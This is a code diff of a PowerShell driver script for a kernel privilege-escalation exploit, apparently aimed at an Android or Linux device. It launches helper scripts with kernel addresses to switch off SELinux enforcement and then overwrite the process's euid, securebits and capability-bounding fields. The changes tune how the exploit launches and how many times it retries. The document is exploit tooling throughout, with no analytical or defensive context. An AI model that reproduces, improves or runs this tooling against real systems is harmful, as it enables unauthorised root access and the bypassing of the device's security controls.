@@ -305,9 +305,9 @@ try {
     if ($enforce -ne 'Permissive') {
         Write-Step "Winning SELinux (up to $Attempts attempts)"
         Sh ("cd $Tmp; rm -f g_selinux.status g_selinux.log; " +
-            "BINGSU_EARLY_RETRY=300 nohup ./bingsu_gate.sh " +
+            "BINGSU_EARLY_RETRY=300 setsid ./bingsu_gate.sh " +
             "$(Hex $selinux) 1 $(Hex $dtor) 1 selinux $Attempts " +
-            "g_selinux.status g_selinux.log 1000000 20000 4096 620 150 0 80 0 0 " +
+            "g_selinux.status g_selinux.log 250000 20000 4096 620 150 0 80 0 0 " +
             ">/dev/null 2>&1 & echo started") | Out-Null
         $status = ''
         $deadline = (Get-Date).AddMinutes(20)
@@ -358,7 +358,7 @@ try {
     Write-Host "  euid=$(Hex $euid) securebits=$(Hex $securebits) cap_bset=$(Hex $capBset)"
 
     Write-Step "Running the three-field chain (up to $Attempts attempts per field)"
-    Sh ("cd $Tmp; rm -f chain.status chain.out; nohup ./bingsu_chain.sh " +
+    Sh ("cd $Tmp; rm -f chain.status chain.out; setsid ./bingsu_chain.sh " +
         "$(Hex $euid) $(Hex $securebits) $(Hex $capBset) " +
         "$(Hex $dtor) $holderPid 30000 $Attempts >chain.out 2>&1 & echo started") | Out-Null
     $chain = ''
